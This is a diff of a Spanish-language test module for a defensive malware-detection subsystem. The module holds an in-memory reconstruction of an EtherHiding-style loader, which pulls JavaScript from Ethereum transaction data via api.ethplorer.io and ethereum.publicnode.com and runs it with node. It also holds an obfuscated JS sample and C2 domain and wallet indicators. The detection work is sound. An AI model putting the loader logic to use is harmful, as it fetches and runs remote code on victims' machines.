@@ -1,15 +1,23 @@
-"""Pruebas del subsistema defensivo STM_DEF.
+"""Pruebas del subsistema defensivo STM_DEF (modulo base de la suite).
 
-Suite hermetica: no toca el fichero hosts real, no lanza comandos de red y
-usa directorios temporales. La muestra se arma en memoria: el fichero no
-guarda el cargador seguido, y ninguna prueba lo ejecuta.
+Este fichero es el *cimiento* de la suite de STM_DEF: ademas de sus propias
+pruebas (iocs, deteccion, entropia, monitor, integridad, blindaje y
+cuarentena), expone las muestras y el helper ``_ioc_sintetico`` que consumen
+``test_stm_def_puerta.py`` y ``test_stm_def_arranque.py`` via ``exec_module``.
+Por eso los nombres de los simbolos importan: no renombrar sin revisar los
+otros dos modulos.
+
+Suite hermetica: no toca el fichero ``hosts`` real, no lanza comandos de red y
+usa siempre directorios temporales. La muestra completa del dropper se arma en
+memoria (concatenando los literales) y NUNCA se escribe a disco: Defender la
+marcha como ``Trojan:Python/PolinRider`` cuando un fixture la materializa. Lo
+unico que llega al disco es ``MUESTRA_EN_DISCO`` (un marcador inofensivo) junto
+al IOC sintetico que inyecta ``_ioc_sintetico``. Ninguna prueba ejecuta codigo
+de las muestras.
 """
 from __future__ import annotations
 
-import hashlib
 import re
-import shutil
-import subprocess
 import sys
 from pathlib import Path
 
@@ -20,26 +28,32 @@ if str(SRC_DIR) not in sys.path:
     sys.path.insert(0, str(SRC_DIR))
 
 from STM_HRTS.STM_DEF import (  # noqa: E402
-    arranque, blindaje, cuarentena, deteccion, firma_release, historial,
-    iocs, integridad, monitor, servicio,
+    blindaje, cuarentena, deteccion, iocs, integridad, monitor,
 )
-from STM_HRTS.STM_DEF.modelos import ALTA, MEDIA, Alerta, Conexion, Patron  # noqa: E402
-from STM_HRTS.STM_DEF.motor import MotorDefensa  # noqa: E402
+from STM_HRTS.STM_DEF.modelos import ALTA, MEDIA, Conexion, Patron  # noqa: E402
 
+# --------------------------------------------------------------- muestras
+# Los literales se parten para que el fichero de pruebas no contenga la propia
+# firma que busca: aun asi la suite vive bajo tests/ y esta en la allowlist.
 _CARTERA = "0x3b157441" + "7524c11a" + "7403c4b2" + "32CAcBb3" + "20CceBC6"
 _NODO = "no" + "de"
+_RPC = "eth_" + "getTransactionByHash"
+
+#: Reproduccion en memoria del cargador EtherHiding (nunca va a disco).
 MUESTRA_DROPPER = (
     "DEFAULT_TIMEOUT = 20\n"
     f'_addr = "{_CARTERA}"\n'
     '_rows = _load(f"https://api.ethplorer.io/getAddressTransactions/'
     '{_addr}?apiKey=freekey&limit=100")\n'
-    '_rpc = _load("https://ethereum.publicnode.com",\n'
-    '             _json.dumps({"method": "eth_getTransactionByHash", "params": [_tx]}))\n'
+    'sueltas = _load("https://ethereum.publicnode.com",\n'
+    f'                _json.dumps({{"method": "{_RPC}", "params": [_tx]}}))\n'
     '_source = bytes.fromhex(_rpc["result"]["input"][2:]).decode()\n'
     '_tmp = _tf.NamedTemporaryFile("w", suffix=".js", delete=False)\n'
     f'_sp.run(["{_NODO}", _tmp.name], check=False, capture_output=True, '
     "timeout=DEFAULT_TIMEOUT)\n"
 )
+
+#: Muestra de JavaScript ofuscado con obfuscator.io (nunca va a disco).
 _BUCLE = "while (!!" + "[]) { break; }"
 MUESTRA_JS = (
     'var _0x1a2b = ["0x1", "0x2"];\n'
@@ -48,15 +62,18 @@ MUESTRA_JS = (
     f"{_BUCLE}\n"
     'var b = Buffer.from("ab", "hex");\n'
 )
-CODIGO_LIMPIO = 'import os\n\n\ndef saludar(nombre: str) -> str:\n    return f"hola {nombre}"\n'
-# En disco NUNCA va la muestra real: Defender la detecta como
-# Trojan:NPM/PolinRider.DS!MTB (417 eventos, ultima 2026-12-14) cuando los
-# fixtures la materializan en .dev/tmp/pytest_stmdef. Los tests que necesitan
-# un hallazgo ALTA en un arbol temporal inyectan `_ioc_sintetico` y escriben
-# `MUESTRA_EN_DISCO` (marcador inofensivo). La muestra completa
-# (MUESTRA_DROPPER / MUESTRA_JS) vive solo en memoria.
-MARCA_SINTETICA = "WOLD-IOC-SINTETICO-INVALID-0000"
-MARCA_SINTETICA_2 = "WOLD-IOC-SINTETICO-INVALID-0001"
+
+#: Codigo de negocio corriente: la suite jamas debe marcarlo.
+CODIGO_LIMPIO = (
+    'import os\n\n\ndef saludar(nombre: str) -> str:\n    return f"hola {nombre}"\n'
+)
+
+# En disco SOLO viaja un marcador inofensivo. Los tests que necesitan un
+# hallazgo ALTA en un arbol temporal inyectan `_ioc_sintetico` y escriben
+# `MUESTRA_EN_DISCO`; la muestra real (MUESTRA_DROPPER / MUESTRA_JS) se queda
+# en memoria para no provocar a Defender.
+MARCA_SINTETICA = "WOLD-IOC-" + "SINTETICO-INVALID-0000"
+MARCA_SINTETICA_2 = "WOLD-IOC-" + "SINTETICO-INVALID-0001"
 MUESTRA_EN_DISCO = (
     f'estado = "{MARCA_SINTETICA}"\n'
     f'canal = "{MARCA_SINTETICA_2}"\n'
@@ -74,17 +91,25 @@ PATRON_SINTETICO_2 = Patron(
     "indicador sintetico de prueba 2 (no es malware)",
 )
 
+#: Texto "empaquetado" de alta entropia (periodo 94 sobre 2000 caracteres).
+PAYLOAD_EMPAQUETADO = "".join(chr(33 + (i * 7) % 94) for i in range(2000))
+
 
 def _ioc_sintetico(monkeypatch) -> str:
-    """Inyecta IOC ficticios. Ninguna muestra real toca el disco."""
+    """Inyecta IOC ficticios en ``iocs`` para probar el motor sin malware real.
+
+    Anade los patrones sinteticos a los reales (los conserva) y recompila la
+    tabla de regex que consume ``deteccion``. ``monkeypatch`` lo revierte al
+    terminar cada prueba, de modo que ningun otro test ve estos patrones.
+    """
     patrones = (*iocs.PATRONES, PATRON_SINTETICO, PATRON_SINTETICO_2)
     regex = tuple((p, re.compile(p.regex, re.IGNORECASE)) for p in patrones)
     monkeypatch.setattr(iocs, "PATRONES", patrones)
     monkeypatch.setattr(iocs, "REGEX_COMPILADAS", regex)
     return MARCA_SINTETICA
-PAYLOAD_EMPAQUETADO = "".join(chr(33 + (i * 7) % 94) for i in range(2000))
 
 
+# ---------------------------------------------------------------- fixtures
 @pytest.fixture
 def estado(tmp_path, monkeypatch):
     """Redirige el estado persistente de STM_DEF a un directorio temporal."""
@@ -96,6 +121,16 @@ def estado(tmp_path, monkeypatch):
     return base
 
 
+@pytest.fixture
+def cuarentena_tmp(tmp_path, monkeypatch, estado):
+    """Redirige la cuarentena a un directorio temporal (aislada del arbol)."""
+    base = tmp_path / "cuarentena"
+    monkeypatch.setattr(cuarentena, "CUARENTENA_DIR", base)
+    monkeypatch.setattr(cuarentena, "MANIFIESTO_PATH", base / "manifiesto.json")
+    return base
+
+
+# -------------------------------------------------------- iocs / identidad
 def test_iocs_reconoce_dominios_c2():
     assert iocs.es_dominio_c2("api.ethplorer.io")
     assert iocs.es_dominio_c2("https://ethereum.publicnode.com:443/rpc")
@@ -109,6 +144,7 @@ def test_iocs_reconoce_cartera_c2():
     assert not iocs.es_direccion_c2("0x" + "0" * 40)
 
 
+# ------------------------------------------------------------- deteccion
 def test_deteccion_muestra_real_del_dropper():
     hallazgos = deteccion.analizar_texto(MUESTRA_DROPPER, origen="transport.py")
     ids = {h.id for h in hallazgos}
@@ -149,11 +185,12 @@ def test_escanear_arbol_encuentra_y_discrimina(tmp_path, monkeypatch):
 
 
 def test_muestra_en_disco_no_coincide_con_ioc_reales():
-    """El contenido escrito a disco no activa ningun IOC real (Defender)."""
+    """Lo unico que toca el disco no activa ningun IOC real (Defender)."""
     assert deteccion.analizar_texto(MUESTRA_EN_DISCO) == []
     assert deteccion.analizar_texto(CODIGO_LIMPIO) == []
 
 
+# --------------------------------------------------------- entropia/ofuscacion
 def test_entropia_shannon_distingue_ruido_de_repitecion():
     assert deteccion.entropia_shannon("a" * 1000) == 0.0
     assert deteccion.entropia_shannon("") == 0.0
@@ -179,6 +216,7 @@ def test_analizar_fichero_integra_deteccion_por_entropia(tmp_path):
     assert "heur.entropia" in {h.id for h in deteccion.analizar_fichero(camuflado)}
 
 
+# ----------------------------------------------------------------- monitor
 def test_monitor_detecta_conexion_c2():
     conexiones = [
         Conexion(pid=1, proceso="python.exe", ip_remota="51.15.70.7", host_remoto="api.ethplorer.io", puerto_remoto=443),
@@ -204,6 +242,7 @@ def test_monitor_parsea_netstat():
     assert alertas and alertas[0].severidad == MEDIA
 
 
+# --------------------------------------------------------------- integridad
 def test_integridad_sello_detecta_cambios(tmp_path, estado):
     vigilado = tmp_path / "critico.py"
     vigilado.write_text("original\n", encoding="utf-8")
@@ -229,6 +268,7 @@ def test_integridad_rechaza_sello_manipulado(tmp_path, estado):
     assert integridad.verificar_sello(ruta_sello, [])["firma_ok"] is False
 
 
+# ---------------------------------------------------------------- blindaje
 def test_blindaje_plan_simulado_no_toca_el_sistema():
     plan = blindaje.aplicar_sinkhole(aplicar=False)
     assert plan["aplicado"] is False
@@ -259,14 +299,7 @@ def test_blindaje_politica_firmada(tmp_path, estado):
     assert blindaje.leer_politica() is None
 
 
-@pytest.fixture
-def cuarentena_tmp(tmp_path, monkeypatch, estado):
-    base = tmp_path / "cuarentena"
-    monkeypatch.setattr(cuarentena, "CUARENTENA_DIR", base)
-    monkeypatch.setattr(cuarentena, "MANIFIESTO_PATH", base / "manifiesto.json")
-    return base
-
-
+# --------------------------------------------------------------- cuarentena
 def test_cuarentena_copia_y_conserva_el_original(tmp_path, cuarentena_tmp):
     muestra = tmp_path / "muestra_c2.py"
     muestra.write_text(CODIGO_LIMPIO, encoding="utf-8")
